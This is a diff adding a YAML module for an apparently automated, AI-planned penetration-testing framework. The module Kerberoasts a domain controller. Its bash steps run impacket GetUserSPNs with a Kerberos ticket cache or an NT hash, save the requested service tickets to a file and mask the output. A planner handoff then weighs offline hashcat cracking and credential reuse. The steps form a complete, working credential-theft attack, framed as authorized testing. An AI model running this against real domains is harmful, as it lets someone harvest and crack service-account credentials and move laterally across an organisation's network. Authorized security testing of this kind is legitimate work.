@@ -1,0 +1,114 @@
+id: ad-kerberoast
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Kerberoasting against authorized domain controller {dc_ip} for the {domain} realm. GetUserSPNs requests service tickets using the credential handle {ccache_path} (Kerberos) or {hash_file} (NT hash) and writes them to a 0600 file under {out_dir}; only the file handle, byte count and ticket count are printed. All stdout is masked, so no ticket blob or hash reaches context. At most two authentication attempts are made with a delay and a repeated-failure stop. Offline cracking and credential reuse are planner decisions; the ticket file is never printed."
+vars:
+  - username
+  - domain
+  - dc_ip
+  - ccache_path
+  - hash_file
+  - out_dir
+noise: 4
+entry: low-priv-creds
+produces:
+  - creds
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - domain-credential-handle-present
+  - dc-reachable
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash impacket-GetUserSPNs GetUserSPNs.py nxc netexec nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v impacket-GetUserSPNs >/dev/null 2>&1 && ! command -v GetUserSPNs.py >/dev/null 2>&1; then
+          echo "skip=ad-kerberoast missing=GetUserSPNs"
+          exit 0
+        fi
+      guard_tools: "bash impacket-GetUserSPNs GetUserSPNs.py nxc netexec nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        gusp=""
+        for c in impacket-GetUserSPNs GetUserSPNs.py; do
+          command -v "$c" >/dev/null 2>&1 && { gusp=$c; break; }
+        done
+        [ -n "$gusp" ] || { echo "GetUserSPNs=absent kerberoast=skipped"; exit 0; }
+        if { [ -z "{ccache_path}" ] || [ ! -r "{ccache_path}" ]; } && [ ! -r "{hash_file}" ]; then
+          echo "credential_handle=absent kerberoast=skipped"
+          exit 0
+        fi
+        out_dir="{out_dir}"
+        [ -n "$out_dir" ] || out_dir="."
+        mkdir -p "$out_dir" 2>/dev/null || out_dir="."
+        umask 077
+        out="$out_dir/kerberoast-{host}-{task_id}.hashes"
+        attempt=0
+        failures=0
+        max_attempts=2
+        delay_seconds=2
+        stop_after_failures=2
+        while [ "$attempt" -lt "$max_attempts" ]; do
+          attempt=$((attempt + 1))
+          if [ -n "{ccache_path}" ] && [ -r "{ccache_path}" ]; then
+            out_txt=$(KRB5CCNAME="{ccache_path}" timeout 90 "$gusp" -k -no-pass -dc-ip "{dc_ip}" -request -outputfile "$out" "{domain}/{username}" 2>&1)
+            rc=$?
+          else
+            h=$(tr -d '\r\n' < "{hash_file}")
+            out_txt=$(timeout 90 "$gusp" -dc-ip "{dc_ip}" -hashes ":$h" -request -outputfile "$out" "{domain}/{username}" 2>&1)
+            rc=$?
+          fi
+          printf '%s\n' "$out_txt" | mask_secret | head -n 40
+          if [ "$rc" -eq 0 ]; then
+            echo "kerberoast=requested attempts=$attempt"
+            break
+          fi
+          failures=$((failures + 1))
+          if [ "$failures" -ge "$stop_after_failures" ]; then
+            echo "kerberoast_stopped=repeated_failures failures=$failures attempts=$attempt"
+            break
+          fi
+          sleep "$delay_seconds"
+        done
+        if [ -f "$out" ]; then
+          chmod 600 "$out" 2>/dev/null || true
+          n=$(grep -c '\$krb5tgs\$' "$out" 2>/dev/null || true)
+          printf 'kerberoast_tickets=%s handle=%s bytes=%s\n' "${n:-0}" "$(basename "$out")" "$(wc -c < "$out")"
+        else
+          echo "kerberoast_tickets=0"
+        fi
+        echo "kerberoast_done=attempts=$attempt failures=$failures max_attempts=$max_attempts delay_seconds=$delay_seconds"
+      max_attempts: 2
+      delay_seconds: 2
+      stop_after_failures: 2
+    needs_llm: false
+    timeout_seconds: 200
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the kerberoast ticket count for {host}. Decide whether the 0600 ticket handle is cracked offline (bounded hashcat) or retained as evidence; never print, paste or persist the ticket blob. If tickets were returned, record the Kerberos service-ticket request as an irreversible audit event and plan credential reuse only inside the authorized target list.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
